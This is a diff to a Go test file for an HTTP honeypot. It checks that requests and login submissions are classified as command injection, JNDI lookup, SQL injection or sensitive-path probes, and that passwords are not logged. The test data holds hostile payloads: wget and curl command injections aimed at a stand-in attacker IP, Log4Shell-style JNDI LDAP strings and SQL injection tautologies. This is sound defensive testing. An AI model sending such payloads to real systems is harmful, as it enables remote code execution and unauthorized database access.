@@ -2,6 +2,7 @@ package honeypot
 
 import (
 	"context"
+	"fmt"
 	"io"
 	"net"
 	"net/http"
@@ -57,6 +58,8 @@ func TestHTTP_ClassifiesRequests(t *testing.T) {
 		{"GET", "/cgi-bin/ping?ip=1.1.1.1%3Bwget%20http%3A%2F%2F203.0.113.10%2Fx.sh", "", "", 404, "command_injection", events.SeverityHigh},
 		{"GET", "/", "", "${jndi:ldap://203.0.113.10/a}", 200, "jndi_lookup", events.SeverityHigh},
 		{"POST", "/api/exec", "cmd=%3Bcurl+203.0.113.10", "", 404, "command_injection", events.SeverityHigh},
+		{"GET", "/item?id=1%27%20OR%20%271%27=%271", "", "", 404, "sql_injection", events.SeverityHigh},
+		{"GET", "/x?a=%zz;wget%20x", "", "", 404, "command_injection", events.SeverityHigh},   // undecodable query still checked raw
 		{"POST", "/api/raw", "%zz;wget x", "", 404, "command_injection", events.SeverityHigh}, // undecodable body still checked raw
 	}
 	for _, tc := range cases {
@@ -77,6 +80,52 @@ func TestHTTP_ClassifiesRequests(t *testing.T) {
 				t.Errorf("got indicator=%q sev=%s", evs[0].Attributes["indicator"], evs[0].Severity)
 			}
 		})
+	}
+}
+
+// Attack text in the login form must be named and raised to high, without
+// storing the password, whatever format the client sends.
+func TestHTTP_LoginPayloadIsClassified(t *testing.T) {
+	cases := []struct{ name, body, wantInd, wantUser string }{
+		{"jndi in username", url.Values{"username": {"${jndi:ldap://203.0.113.10/a}"}, "password": {"hunter2"}}.Encode(), "jndi_lookup", "${jndi:ldap://203.0.113.10/a}"},
+		{"sql in password", url.Values{"username": {"admin"}, "password": {"hunter2' OR '1'='1"}}.Encode(), "sql_injection", "admin"},
+		{"json body", `{"username":"${jndi:ldap://203.0.113.10/a}","password":"hunter2"}`, "jndi_lookup", ""},
+		{"broken encoding", "username=root&password=hunter2&x=%zz;wget x", "command_injection", "root"},
+	}
+	for _, tc := range cases {
+		t.Run(tc.name, func(t *testing.T) {
+			rec, mem := newRecorder()
+			w := httptest.NewRecorder()
+			(&HTTP{Rec: rec}).Handler().ServeHTTP(w, httptest.NewRequest("POST", "/login", strings.NewReader(tc.body)))
+			e := mem.Events()[0]
+			if w.Code != http.StatusUnauthorized || e.Type != events.TypeHoneypotAuthAttempt || e.Severity != events.SeverityHigh ||
+				e.Attributes["indicator"] != tc.wantInd || e.Attributes["username"] != tc.wantUser {
+				t.Errorf("code %d event %+v", w.Code, e)
+			}
+			if strings.Contains(e.Summary+fmt.Sprint(e.Attributes), "hunter2") {
+				t.Errorf("password leaked: %+v", e)
+			}
+		})
+	}
+}
+
+func TestHTTP_SensitivePathInLoginKeepsMedium(t *testing.T) {
+	rec, mem := newRecorder()
+	(&HTTP{Rec: rec}).Handler().ServeHTTP(httptest.NewRecorder(), httptest.NewRequest("POST", "/login?next=/.env", nil))
+	if e := mem.Events()[0]; e.Severity != events.SeverityMedium || e.Attributes["indicator"] != "sensitive_path" {
+		t.Errorf("event %+v", e)
+	}
+}
+
+func TestHTTP_PayloadInAnyHeader(t *testing.T) {
+	rec, mem := newRecorder()
+	req := httptest.NewRequest("GET", "/", nil)
+	req.Header.Set("X-Api-Version", "${jndi:ldap://203.0.113.10/a}")
+	(&HTTP{Rec: rec}).Handler().ServeHTTP(httptest.NewRecorder(), req)
+	e := mem.Events()[0]
+	if e.Severity != events.SeverityHigh || e.Attributes["indicator"] != "jndi_lookup" ||
+		e.Attributes["indicator_header"] != "X-Api-Version" || !strings.Contains(e.Attributes["header_value"], "jndi:") {
+		t.Errorf("event %+v", e)
 	}
 }
 
